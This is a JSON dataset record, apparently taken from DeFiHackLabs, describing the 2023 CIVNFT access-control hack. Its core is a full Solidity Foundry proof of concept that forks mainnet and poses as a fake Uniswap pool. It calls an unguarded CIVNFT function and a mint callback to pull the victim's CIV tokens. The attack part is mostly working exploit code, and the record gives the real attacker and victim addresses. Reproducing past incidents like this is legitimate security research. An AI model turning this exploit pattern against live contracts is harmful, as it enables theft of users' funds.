@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230708_civnft",
+  "slug": "civnft_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "CIVNFT",
+  "attack_date": "2023-07-08",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "CIVNFT - Lack of access control - Lost: ~$180k - Lost: ~$180k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~180K USD$\n// Attacker : https://etherscan.io/address/0xbf9df575670c739d9bf1424d4913e7244ed3ff66\n// Attack Contract : https://etherscan.io/address/0x1ae3929e1975043e5443868be91cac12d8cc25ec\n// Vulnerable Contract : https://etherscan.io/address/0xf169bd68ed72b2fdc3c9234833197171aa000580\n// Attack Tx : https://etherscan.io/tx/0x93a033917fcdbd5fe8ae24e9fe22f002949cba2f621a1c43a54f6519479caceb\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1677722208893022210\n// https://news.civfund.org/civtrade-hack-analysis-9a2398a6bc2e\n// https://blog.solidityscan.com/civnft-hack-analysis-4ee79b8c33d1\n\n// Similar incident: https://github.com/SunWeb3Sec/DeFiHackLabs#20230708-civfund---lack-of-access-control\n\ncontract CIVNFTTest is Test {\n    struct Slot0 {\n        // the current price\n        uint160 sqrtPriceX96;\n        // the current tick\n        int24 tick;\n        // the most-recently updated index of the observations array\n        uint16 observationIndex;\n        // the current maximum number of observations that are being stored\n        uint16 observationCardinality;\n        // the next maximum number of observations to store, triggered in observations.write\n        uint16 observationCardinalityNext;\n        // the current protocol fee as a percentage of the swap fee taken on withdrawal\n        // represented as an integer denominator (1/x)%\n        uint8 feeProtocol;\n        // whether the pool is locked\n        bool unlocked;\n    }\n\n    IERC20 private constant CIV = IERC20(0x37fE0f067FA808fFBDd12891C0858532CFE7361d);\n    IERC20 private constant WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    address private constant CIVNFT = 0xF169BD68ED72B2fdC3C9234833197171AA000580;\n    address private constant victim = 0x512e9701D314b365921BcB3b8265658A152C9fFD;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 17_649_875);\n        cheats.label(address(CIV), \"CIV\");\n        cheats.label(address(WETH), \"WETH\");\n        cheats.label(CIVNFT, \"CIVNFT\");\n        cheats.label(victim, \"victim\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Attacker CIV balance before exploit\", CIV.balanceOf(address(this)), CIV.decimals());\n        // Calling vulnerable function in CIVNFT contract\n        call0x7ca06d68();\n        emit log_named_decimal_uint(\"Attacker CIV balance after exploit\", CIV.balanceOf(address(this)), CIV.decimals());\n    }\n\n    function token0() external view returns (address) {\n        return address(CIV);\n    }\n\n    function token1() external view returns (address) {\n        return address(WETH);\n    }\n\n    function tickSpacing() external pure returns (int24) {\n        return 60;\n    }\n\n    function slot0() external pure returns (Slot0 memory) {\n        return Slot0({\n            sqrtPriceX96: 590_212_530_842_204_246_875_907_781,\n            tick: -97_380,\n            observationIndex: 0,\n            observationCardinality: 1,\n            observationCardinalityNext: 1,\n            feeProtocol: 0,\n            unlocked: true\n        });\n    }\n\n    function mint(\n        address recipient,\n        int24 tickLower,\n        int24 tickUpper,\n        uint128 amount,\n        bytes calldata data\n    ) external returns (uint256 amount0, uint256 amount1) {\n        callUniswapV3MintCallback();\n    }\n\n    function call0x7ca06d68() internal {\n        (bool success,) = CIVNFT.call(\n            abi.encodeWithSelector(\n                bytes4(0x7ca06d68), // vulnerable function selector\n                address(this), // fake uniswap pool\n                abi.encodePacked(\"0.000059\"),\n                -97_385, // int24 tick\n                195_476_868_337_608_980_000_000, // uint256\n                0, // uint256\n                true // bool\n            )\n        );\n        require(success, \"Call to CIVNFT failed\");\n    }\n\n    function callUniswapV3MintCallback() internal {\n        bytes memory data = abi.encode(victim, victim);\n        (bool success,) = CIVNFT.call(abi.encodeWithSelector(bytes4(0xd3487997), CIV.balanceOf(victim), 0, data));\n        require(success, \"Call to Uniswap callback failed\");\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-07/CIVNFT_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$180k"
+  }
+}
